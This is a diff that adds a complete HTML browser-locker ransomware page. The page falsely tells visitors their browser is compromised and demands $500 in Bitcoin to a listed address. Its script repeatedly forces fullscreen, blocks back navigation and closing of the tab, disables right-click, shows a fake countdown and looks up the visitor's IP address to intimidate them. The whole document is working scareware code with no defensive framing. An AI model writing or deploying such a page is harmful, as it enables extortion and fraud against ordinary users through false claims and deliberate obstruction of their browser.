@@ -1,0 +1,66 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>LOCKED</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { background: #0a0a0a; color: #ff0000; font-family: 'Courier New', monospace; height: 100vh; width: 100vw; overflow: hidden; display: flex; justify-content: center; align-items: center; flex-direction: column; text-align: center; user-select: none; }
+        .container { padding: 20px; border: 2px solid #ff0000; box-shadow: 0 0 50px #ff000066; max-width: 90%; }
+        h1 { font-size: 4rem; text-shadow: 0 0 20px #ff0000; animation: pulse 1.5s infinite; }
+        p { font-size: 1.2rem; margin: 20px 0; color: #fff; }
+        .note { background: #1a1a1a; padding: 15px; border-left: 4px solid #ff0000; font-size: 0.9rem; color: #ccc; }
+        .btn { background: #ff0000; color: #fff; border: none; padding: 12px 30px; font-size: 1.2rem; font-weight: bold; cursor: pointer; margin-top: 20px; text-transform: uppercase; transition: 0.3s; }
+        .btn:hover { background: #cc0000; transform: scale(1.05); }
+        #countdown { font-size: 2rem; color: #ffaa00; margin: 15px 0; }
+        @keyframes pulse { 0% { opacity: 1; } 50% { opacity: 0.5; } 100% { opacity: 1; } }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>⚠ LOCKED ⚠</h1>
+        <p>Your browser has been <span style="color:#ff0000;">compromised</span>.</p>
+        <div class="note">
+            <strong>YOUR IP:</strong> <span id="ip">Fetching...</span><br>
+            <strong>DEVICE:</strong> <span id="device">Fetching...</span><br>
+            <strong>MESSAGE:</strong> To unlock this screen, transfer <span style="color:#ffaa00;">$500</span> in Bitcoin to:<br>
+            <span style="color:#00ff00; font-size:1.1rem;">1A1zP1eP5QGefi2DMPTfTL5SLmv7DivfNa</span>
+        </div>
+        <div id="countdown">Time remaining: 00:59</div>
+        <button class="btn" onclick="alert('Access denied. Pay the ransom.')">UNLOCK NOW</button>
+        <p style="font-size:0.7rem; color:#666; margin-top:30px;">Don't try to close this tab. It won't work.</p>
+    </div>
+    <script>
+        function goFullScreen() {
+            var elem = document.documentElement;
+            if (elem.requestFullscreen) { elem.requestFullscreen(); }
+            else if (elem.webkitRequestFullscreen) { elem.webkitRequestFullscreen(); }
+            else if (elem.msRequestFullscreen) { elem.msRequestFullscreen(); }
+        }
+        goFullScreen();
+        history.pushState(null, null, location.href);
+        window.onpopstate = function () { history.go(1); };
+        window.onbeforeunload = function (e) {
+            e.preventDefault();
+            e.returnValue = "You cannot leave this page.";
+            return "You cannot leave this page.";
+        };
+        setInterval(function() {
+            if (!document.fullscreenElement) { goFullScreen(); }
+        }, 500);
+        let timeLeft = 60;
+        let timer = setInterval(function() {
+            timeLeft--;
+            let mins = Math.floor(timeLeft / 60);
+            let secs = timeLeft % 60;
+            document.getElementById('countdown').innerText = "Time remaining: " + (mins < 10 ? '0' + mins : mins) + ":" + (secs < 10 ? '0' + secs : secs);
+            if (timeLeft <= 0) { clearInterval(timer); document.getElementById('countdown').innerHTML = "<span style='color:red;'>TIME EXPIRED. PAY NOW.</span>"; }
+        }, 1000);
+        fetch('https://ipapi.co/json/').then(response => response.json()).then(data => { document.getElementById('ip').innerText = data.ip || "Unknown"; document.getElementById('device').innerText = navigator.userAgent || "Unknown"; }).catch(() => { document.getElementById('ip').innerText = "Hidden"; document.getElementById('device').innerText = navigator.userAgent || "Unknown"; });
+        document.addEventListener('click', function() { alert("PAY THE RANSOM TO UNLOCK YOUR BROWSER."); });
+        document.addEventListener('contextmenu', event => event.preventDefault());
+        console.log("Ransomware HTML loaded.");
+    </script>
+</body>
+</html>
